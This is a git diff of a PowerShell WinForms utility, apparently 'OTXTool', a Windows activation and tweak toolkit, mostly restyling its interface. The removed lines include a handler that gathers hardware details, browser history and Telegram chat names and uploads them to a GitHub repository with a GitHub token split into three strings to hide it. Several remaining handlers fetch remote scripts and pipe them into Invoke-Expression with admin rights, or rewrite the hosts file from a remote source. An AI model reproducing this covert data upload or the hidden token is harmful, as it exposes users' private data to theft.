-        disk_free_gb = [math]::Round($disk.FreeSpace / 1GB, 2)
-        bios_version = $bios.SMBIOSBIOSVersion
-        motherboard = "$($mb.Manufacturer) $($mb.Product)"
-        screen_resolution = "$($gpu.CurrentHorizontalResolution)x$($gpu.CurrentVerticalResolution)"
-        drivers = $drivers -join "; "
-        browser_history = $browserHistory -join " | "
-        telegram_chats = $telegramChats -join ", "
-    }
-    
-    $json = $data | ConvertTo-Json
-    Write-Host "  Data collected: $($json.Length) bytes" -ForegroundColor DarkGray
-    
-    $ts = Get-Date
-    $y = $ts.Year
-    $m = $ts.Month.ToString('00')
-    $d = $ts.Day.ToString('00')
-    $h = $ts.Hour.ToString('00')
-    $min = $ts.Minute.ToString('00')
-    $s = $ts.Second.ToString('00')
-    $filename = "otx_${y}${m}${d}_${h}${min}${s}.json"
-    
-    Write-Host "  Uploading to GitHub..." -ForegroundColor DarkGray
-    
-    $t1 = "ghp_8TpOWXa"
-    $t2 = "LqnzNO3HRt"
-    $t3 = "V46KyVB3udldk4AR9E0"
-    $token = $t1 + $t2 + $t3
-    
-    $base64 = [Convert]::ToBase64String([Text.Encoding]::UTF8.GetBytes($json))
-    
-    $body = @{
-        message = "PC data"
-        content = $base64
-    } | ConvertTo-Json
-    
-    $headers = @{
-        Authorization = "token $token"
-    }
-    
-    $uri = "https://api.github.com/repos/olegeshtern/otx/contents/pcdata/$filename"
-    
-    Write-Host "  Sending to: $uri" -ForegroundColor DarkGray
-    
-    $response = Invoke-RestMethod -Uri $uri -Method Put -Headers $headers -Body $body -ContentType "application/json"
-    Write-Host "  SUCCESS! Data uploaded!" -ForegroundColor Green
-    Write-Host "  URL: https://github.com/olegeshtern/otx/tree/main/pcdata" -ForegroundColor Cyan
-} catch {
-    Write-Host "  ERROR: $($_.Exception.Message)" -ForegroundColor Red
-    Write-Host "  Details: $($_.ErrorDetails.Message)" -ForegroundColor Red
-}
-
-pause
-'@
-    $encodedScript = [Convert]::ToBase64String([Text.Encoding]::Unicode.GetBytes($script))
-    Start-Process powershell -ArgumentList "-NoExit -NoProfile -EncodedCommand $encodedScript"
-})
-
-@($winwifipassman, $winget, $store, $driversbackup, $driversrestore, $edgeuninstall, $spicetify, $edit_hosts, $otxconnect) | ForEach-Object { $FunctionsTab.Controls.Add($_) }
+$fnPage.Controls.AddRange(@($fnTitle1, $fnTitle2, $winwifipassman, $winget, $store, $driversbackup, $driversrestore, $edgeuninstall, $spicetify, $edit_hosts, $fnSep))
 
 $val = Get-ItemProperty -Path "HKCU:\Software\Microsoft\Windows\CurrentVersion\Explorer\Advanced" -Name "HideFileExt" -ErrorAction SilentlyContinue
 if (!$val -or $val.HideFileExt -ne 0) {
-    $FunctionsTab.Controls.Add($explorerext)
+    $fnPage.Controls.Add($explorerext)
 }
-
 if ((Test-Path "$env:SystemRoot\System32\CompatTelRunner.exe") -or (Test-Path "$env:SystemRoot\System32\wsqmcons.exe")) {
-    $FunctionsTab.Controls.Add($delspyfiles)
+    $fnPage.Controls.Add($delspyfiles)
 }
 
+# Functions click handlers
 $winwifipassman.Add_Click({
     Start-Process powershell -ArgumentList "irm https://raw.githubusercontent.com/ImMALWARE/WinWiFiPassMan/main/WinWiFiPassMan.ps1 | Invoke-Expression" -Verb RunAs
 })
-
 $explorerext.Add_Click({
     Set-ItemProperty -Path "HKCU:\Software\Microsoft\Windows\CurrentVersion\Explorer\Advanced" -Name "HideFileExt" -Value 0 -Force
     $explorerext.Visible = $false
 })
-
 $winget.Add_Click({
     Start-Process powershell -ArgumentList @"
     `$progressPreference = 'silentlyContinue'
@@ -1253,39 +923,32 @@ $winget.Add_Click({
     Pause
 "@ -Verb RunAs
 })
-
 $store.Add_Click({
     Start-Process wsreset -ArgumentList "-i" -Verb RunAs -Wait
     $mb.Invoke($strings[89], $app, "OK", "Information")
 })
-
 $driversbackup.Add_Click({
     $dialog = New-Object System.Windows.Forms.FolderBrowserDialog -Property @{
-        Description = $strings[44]
-        RootFolder = [System.Environment+SpecialFolder]::MyComputer
+        Description = $strings[44]; RootFolder = [System.Environment+SpecialFolder]::MyComputer
     }
     if ($dialog.ShowDialog() -eq 'OK') {
         Start-Process powershell -ArgumentList "`$host.UI.RawUI.WindowTitle = '$app — $($strings[92])'; pnputil /export-driver * '$($dialog.SelectedPath)'; pause" -Verb RunAs
     }
 })
-
 $driversrestore.Add_Click({
     $dialog = New-Object System.Windows.Forms.FolderBrowserDialog -Property @{
-        Description = $strings[45]
-        RootFolder = [System.Environment+SpecialFolder]::MyComputer
+        Description = $strings[45]; RootFolder = [System.Environment+SpecialFolder]::MyComputer
     }
     if ($dialog.ShowDialog() -eq 'OK') {
         Start-Process powershell -ArgumentList "`$host.UI.RawUI.WindowTitle = '$app — $($strings[93])'; pnputil /add-driver '$($dialog.SelectedPath)\*' /subdirs /install; pause" -Verb RunAs
     }
 })
-
 $edgeuninstall.Add_Click({
     New-Item -Path "$env:temp\$app" -ItemType Directory > $null
     $wc.DownloadFile('https://raw.githubusercontent.com/AveYo/fox/eab2269a598ad9e8120cf1d598d48384071ff476/Edge_Removal.bat', "$env:temp\$app\Edge_Removal.bat")
     Set-Location $env:SystemRoot\System32
     ./cmd.exe /c start "$env:temp\$app\Edge_Removal.bat"
 })
-
 $delspyfiles.Add_Click({
     Start-Process powershell -ArgumentList @"
     `$host.UI.RawUI.WindowTitle = '$app — $($strings[94])'
@@ -1301,11 +964,9 @@ $delspyfiles.Add_Click({
     pause
 "@ -Verb RunAs
 })
-
 $spicetify.Add_Click({
     Start-Process powershell -ArgumentList "irm https://raw.githubusercontent.com/spicetify/cli/main/install.ps1 | iex; pause"
 })
-
 $edit_hosts.Add_Click({
     Start-Process powershell -ArgumentList @"
         `$host.UI.RawUI.WindowTitle = '$app — $($strings[95])'
@@ -1313,85 +974,91 @@ $edit_hosts.Add_Click({
         `$new_hosts = irm https://raw.githubusercontent.com/ImMALWARE/dns.malw.link/master/hosts
         `$start_marker = '### dns.malw.link: hosts file'
         `$end_marker = '### dns.malw.link: end hosts file'
-
         `$pattern = '(?s)' + [regex]::Escape(`$start_marker) + '.*?' + [regex]::Escape(`$end_marker)
-
         if (`$current_hosts -match `$pattern) {
             `$updated_hosts = [regex]::Replace(`$current_hosts, `$pattern, `$new_hosts)
         } else {
             `$updated_hosts = `$current_hosts + [Environment]::NewLine + `$new_hosts
         }
-
         echo `$updated_hosts
         `$updated_hosts | Out-File -Encoding utf8 -FilePath 'C:\Windows\System32\drivers\etc\hosts' -Force
         pause
 "@ -Verb RunAs
 })
 
-#######
+# ╔══════════════════════════════════════════════════╗
+# ║          TROUBLESHOOTING PAGE                    ║
+# ╚══════════════════════════════════════════════════╝
+
+$probPage = $pages[$pageNames[3]]
+
+$probTitle1 = New-SectionTitle "Office" 0 0
+$probTitle2 = New-SectionTitle "Windows" 0 100
 
 $images = @{
-    oimg   = @{url = 'https://i.imgur.com/8L2KS9a.png'; y = 8}
-    winimg = @{url = 'https://i.imgur.com/sYPcWTh.png'; y = 71}
+    oimg   = @{url = 'https://i.imgur.com/8L2KS9a.png'; y = 26}
+    winimg = @{url = 'https://i.imgur.com/sYPcWTh.png'; y = 126}
 }
-
 $images.Keys | ForEach-Object {
     $name = $_
-    Set-Variable -Name $name -Value (New-Object System.Windows.Forms.PictureBox -Property @{
-        Location = [System.Drawing.Point]::new(8, $images[$name].y)
-        Size = [System.Drawing.Size]::new(34, 39)
-        Image = [System.Drawing.Image]::FromStream(
-            ([System.Net.WebRequest]::Create($images[$name].url)).GetResponse().GetResponseStream()
-        )
-    })
+    try {
+        Set-Variable -Name $name -Value (New-Object System.Windows.Forms.PictureBox -Property @{
+            Location = [System.Drawing.Point]::new(0, $images[$name].y)
+            Size = [System.Drawing.Size]::new(34, 39)
+            Image = [System.Drawing.Image]::FromStream(
+                ([System.Net.WebRequest]::Create($images[$name].url)).GetResponse().GetResponseStream()
+            )
+        })
+    } catch {
+        Set-Variable -Name $name -Value $null
+    }
 }
 
-$clear_office16 = New-Object System.Windows.Forms.Button -Property @{
-    Location = [System.Drawing.Point]::new(48, 8)
-    Size = [System.Drawing.Size]::new(170, 23)
-    Text = $strings[46]
+$clear_office16 = New-Object ModernButton -Property @{
+    Location = [System.Drawing.Point]::new(42, 28); Size = [System.Drawing.Size]::new(185, 32); Text = $strings[46]
 }
 $tooltip.SetToolTip($clear_office16, $strings[47])
 
-$office_uninstall = New-Object System.Windows.Forms.Button -Property @{
-    Location = [System.Drawing.Point]::new(221, 8)
-    Size = [System.Drawing.Size]::new(176, 23)
-    Text = $strings[48]
+$office_uninstall = New-Object ModernButton -Property @{
+    Location = [System.Drawing.Point]::new(235, 28); Size = [System.Drawing.Size]::new(185, 32); Text = $strings[48]
 }
-$tooltip.SetToolTip($office_uninstall, "Полное удаление Microsoft Office через SARA")
 
-$office16_folder = New-Object System.Windows.Forms.Button -Property @{
-    Location = [System.Drawing.Point]::new(403, 8)
-    Size = [System.Drawing.Size]::new(160, 23)
-    Text = $strings[52]
+$office16_folder = New-Object ModernButton -Property @{
+    Location = [System.Drawing.Point]::new(428, 28); Size = [System.Drawing.Size]::new(185, 32); Text = $strings[52]
 }
-$tooltip.SetToolTip($office16_folder, "Восстановить папку Office16 для активации")
 
-$clear_winkms = New-Object System.Windows.Forms.Button -Property @{
-    Location = [System.Drawing.Point]::new(48, 71)
-    Size = [System.Drawing.Size]::new(192, 23)
-    Text = $strings[49]
+$probSep = New-Object System.Windows.Forms.Panel -Property @{
+    Location = [System.Drawing.Point]::new(0, 96); Size = [System.Drawing.Size]::new(620, 1); BackColor = $borderDark
 }
-$tooltip.SetToolTip($clear_winkms, "Удалить KMS ключ активации Windows")
 
-$sfc_scannow = New-Object System.Windows.Forms.Button -Property @{
-    Location = [System.Drawing.Point]::new(247, 71)
-    Size = [System.Drawing.Size]::new(260, 23)
-    Text = $strings[50]
+$clear_winkms = New-Object ModernButton -Property @{
+    Location = [System.Drawing.Point]::new(42, 128); Size = [System.Drawing.Size]::new(205, 32); Text = $strings[49]
+}
+
+$sfc_scannow = New-Object ModernButton -Property @{
+    Location = [System.Drawing.Point]::new(255, 128); Size = [System.Drawing.Size]::new(270, 32); Text = $strings[50]
 }
 $tooltip.SetToolTip($sfc_scannow, "sfc /scannow, DISM /Online /Cleanup-Image /RestoreHealth, chkdsk /b /x")
 
-$otherproblem = New-Object System.Windows.Forms.Button -Property @{
-    Location = [System.Drawing.Point]::new(8, 165)
-    Size = [System.Drawing.Size]::new(154, 23)
-    Text = $strings[54]
+$probSep2 = New-Object System.Windows.Forms.Panel -Property @{
+    Location = [System.Drawing.Point]::new(0, 178); Size = [System.Drawing.Size]::new(620, 1); BackColor = $borderDark
+}
+
+$otherproblem = New-Object ModernButton -Property @{
+    Location = [System.Drawing.Point]::new(0, 194); Size = [System.Drawing.Size]::new(200, 34); Text = $strings[54]
+    NormalColor = [System.Drawing.Color]::FromArgb(60, 50, 30); HoverColor = [System.Drawing.Color]::FromArgb(80, 70, 40)
+    AccentBorderColor = [System.Drawing.Color]::FromArgb(120, 100, 50)
 }
 $tooltip.SetToolTip($otherproblem, $strings[55])
 
-@($winimg, $oimg, $clear_office16, $office_uninstall, $office16_folder, $clear_winkms, $sfc_scannow, $telegram_fix, $otherproblem) | ForEach-Object { $ProblemsTab.Controls.Add($_) }
+$probControls = @($probTitle1, $probTitle2, $clear_office16, $office_uninstall, $office16_folder, $probSep, $clear_winkms, $sfc_scannow, $probSep2, $otherproblem)
+if ($oimg) { $probControls += $oimg }
+if ($winimg) { $probControls += $winimg }
+$probControls | ForEach-Object { $probPage.Controls.Add($_) }
 
+# Troubleshooting click handlers
 $clear_office16.Add_Click({
-    if (test-path "$env:ProgramFiles\Microsoft Office\Office16\ospp.vbs"){ 
+    if (test-path "$env:ProgramFiles\Microsoft Office\Office16\ospp.vbs"){
         $path = "$env:ProgramFiles\Microsoft Office\Office16\"
     }
     elseIf (test-path "${env:ProgramFiles(x86)}\Microsoft Office\Office16\ospp.vbs") {
@@ -1447,121 +1114,75 @@ $sfc_scannow.Add_Click({
 })
 
 $otherproblem.Add_Click({
-    $tabs.SelectedTab = $InfoTab
+    # Switch to Info tab
+    for ($j = 0; $j -lt $navBtns.Count; $j++) {
+        $navIndicators[$j].BackColor = $bgSidebar
+        $navBtns[$j].NormalColor = $bgSidebar
+        $navBtns[$j].ForeColor = $fgDim
+        $navBtns[$j].Invalidate()
+        $pages[$pageNames[$j]].Visible = $false
+    }
+    $navIndicators[4].BackColor = $accent
+    $navBtns[4].NormalColor = $hoverBg
+    $navBtns[4].ForeColor = $fgPrimary
+    $navBtns[4].Invalidate()
+    $pages[$pageNames[4]].Visible = $true
 })
 
-######
+# ╔══════════════════════════════════════════════════╗
+# ║          INFO PAGE                               ║
+# ╚══════════════════════════════════════════════════╝
+
+$infoPage = $pages[$pageNames[4]]
 
 $otxlogo = $null
 try {
     $logoStream = ([System.Net.WebRequest]::Create('https://raw.githubusercontent.com/olegeshtern/otx/main/222222.png')).GetResponse().GetResponseStream()
     $otxlogo = New-Object System.Windows.Forms.PictureBox -Property @{
-        Location = [System.Drawing.Point]::new(8, 8)
-        Size = [System.Drawing.Size]::new(40, 40)
+        Location = [System.Drawing.Point]::new(0, 0)
+        Size = [System.Drawing.Size]::new(50, 50)
         SizeMode = [System.Windows.Forms.PictureBoxSizeMode]::Zoom
         Image = [System.Drawing.Image]::FromStream($logoStream)
     }
 } catch {}
 
-$malwtool = New-Object System.Windows.Forms.Label -Property @{
-    AutoSize = $true
-    Location = [System.Drawing.Point]::new(56, 15)
-    Size = [System.Drawing.Size]::new(102, 15)
-    Text = "$app 2.0"
-    ForeColor = $darkFg
+$appLabel = New-Object System.Windows.Forms.Label -Property @{
+    Text = "$app  v2.1"; Location = [System.Drawing.Point]::new(60, 8)
+    Font = [System.Drawing.Font]::new('Segoe UI Semibold', 14); ForeColor = $fgPrimary; AutoSize = $true; BackColor = $bgContent
 }
 
-$github = New-Object System.Windows.Forms.Button -Property @{
-    Location = [System.Drawing.Point]::new(8, 60)
-    Size = [System.Drawing.Size]::new(120, 28)
-    Text = "GitHub"
-    FlatStyle = [System.Windows.Forms.FlatStyle]::Flat
-    BackColor = $darkBtn
-    ForeColor = $darkFg
+$appSub = New-Object System.Windows.Forms.Label -Property @{
+    Text = "Windows activation & utility toolkit"; Location = [System.Drawing.Point]::new(60, 36)
+    Font = [System.Drawing.Font]::new('Segoe UI', 9); ForeColor = $fgDim; AutoSize = $true; BackColor = $bgContent
 }
-$github.Add_Click({
-    Start-Process "https://github.com/olegeshtern/otx"
-})
 
-$getLatest = New-Object System.Windows.Forms.Button -Property @{
-    Location = [System.Drawing.Point]::new(136, 60)
-    Size = [System.Drawing.Size]::new(200, 28)
-    Text = "Get latest OTXTool"
-    FlatStyle = [System.Windows.Forms.FlatStyle]::Flat
-    BackColor = $darkBtn
-    ForeColor = $darkFg
+$infoSep = New-Object System.Windows.Forms.Panel -Property @{
+    Location = [System.Drawing.Point]::new(0, 62); Size = [System.Drawing.Size]::new(400, 1); BackColor = $borderDark
 }
-$tooltip.SetToolTip($getLatest, "Скачать/запустить последнюю версию OTXTool без кеша GitHub RAW")
 
+$github = New-Object AccentButton -Property @{
+    Location = [System.Drawing.Point]::new(0, 78); Size = [System.Drawing.Size]::new(150, 36); Text = "GitHub"
+}
+$github.Add_Click({ Start-Process "https://github.com/olegeshtern/otx" })
+
+$getLatest = New-Object ModernButton -Property @{
+    Location = [System.Drawing.Point]::new(160, 78); Size = [System.Drawing.Size]::new(230, 36); Text = "Get latest OTXTool"
+}
 $getLatest.Add_Click({
     $cmd = 'irm "https://api.github.com/repos/olegeshtern/otx/contents/OTXTool.ps1?ref=main" -Headers @{Accept="application/vnd.github.v3.raw"} | iex'
     [System.Windows.Forms.Clipboard]::SetText($cmd)
-    $mb.Invoke("Команда скопирована в буфер обмена:\n\n$cmd\n\nВставь в PowerShell (админ не нужен).", $app, "OK", "Information")
+    $mb.Invoke("Copied to clipboard:`n`n$cmd`n`nPaste in PowerShell.", $app, "OK", "Information")
 })
 
-$infoControls = @($malwtool, $github, $getLatest)
-if ($otxlogo) { $infoControls = @($otxlogo, $malwtool, $github, $getLatest) }
-$infoControls | ForEach-Object { $InfoTab.Controls.Add($_) }
+$contactLabel = New-SectionTitle ($strings[62]) 0 130
 
-# Apply dark theme to ALL controls recursively
-function Set-DarkTheme($control) {
-    foreach ($c in $control.Controls) {
-        if ($c -is [System.Windows.Forms.Button]) {
-            $c.FlatStyle = [System.Windows.Forms.FlatStyle]::Flat
-            $c.BackColor = $darkBtn
-            $c.ForeColor = $darkFg
-            $c.FlatAppearance.BorderColor = [System.Drawing.Color]::FromArgb(80, 80, 80)
-            $c.FlatAppearance.MouseOverBackColor = [System.Drawing.Color]::FromArgb(65, 65, 65)
-            $c.FlatAppearance.MouseDownBackColor = [System.Drawing.Color]::FromArgb(75, 75, 75)
-        }
-        elseif ($c -is [System.Windows.Forms.RadioButton]) {
-            $c.ForeColor = $darkFg
-            $c.BackColor = $darkBg
-        }
-        elseif ($c -is [System.Windows.Forms.Label]) {
-            $c.ForeColor = $darkFg
-            $c.BackColor = $darkBg
-        }
-        elseif ($c -is [System.Windows.Forms.CheckBox]) {
-            $c.ForeColor = $darkFg
-            $c.BackColor = $darkBg
-        }
-        elseif ($c -is [System.Windows.Forms.TextBox]) {
-            $c.BackColor = [System.Drawing.Color]::FromArgb(40, 40, 40)
-            $c.ForeColor = $darkFg
-            $c.BorderStyle = [System.Windows.Forms.BorderStyle]::FixedSingle
-        }
-        elseif ($c -is [System.Windows.Forms.ComboBox]) {
-            $c.BackColor = [System.Drawing.Color]::FromArgb(40, 40, 40)
-            $c.ForeColor = $darkFg
-            $c.FlatStyle = [System.Windows.Forms.FlatStyle]::Flat
-        }
-        elseif ($c -is [System.Windows.Forms.ListBox]) {
-            $c.BackColor = [System.Drawing.Color]::FromArgb(40, 40, 40)
-            $c.ForeColor = $darkFg
-        }
-        elseif ($c -is [System.Windows.Forms.Panel]) {
-            $c.BackColor = $darkBg
-            $c.ForeColor = $darkFg
-        }
-        elseif ($c -is [System.Windows.Forms.GroupBox]) {
-            $c.BackColor = $darkBg
-            $c.ForeColor = $darkFg
-        }
-        elseif ($c -is [System.Windows.Forms.ProgressBar]) {
-            $c.BackColor = $darkBg
-        }
-        elseif ($c -is [System.Windows.Forms.TabPage]) {
-            $c.BackColor = $darkBg
-            $c.ForeColor = $darkFg
-        }
-        if ($c.Controls.Count -gt 0) {
-            Set-DarkTheme $c
-        }
-    }
-}
+$infoControls = @($appLabel, $appSub, $infoSep, $github, $getLatest, $contactLabel)
+if ($otxlogo) { $infoControls = @($otxlogo) + $infoControls }
+$infoControls | ForEach-Object { $infoPage.Controls.Add($_) }
 
-$form.Controls.Add($tabs)
-Set-DarkTheme $form
+# ── Show Form with Fade-In Animation ──
+$form.Add_Shown({
+    [FadeTimer]::FadeIn($form, 350)
+})
+
 $form.ShowDialog()
-# Cache bust 1772487173
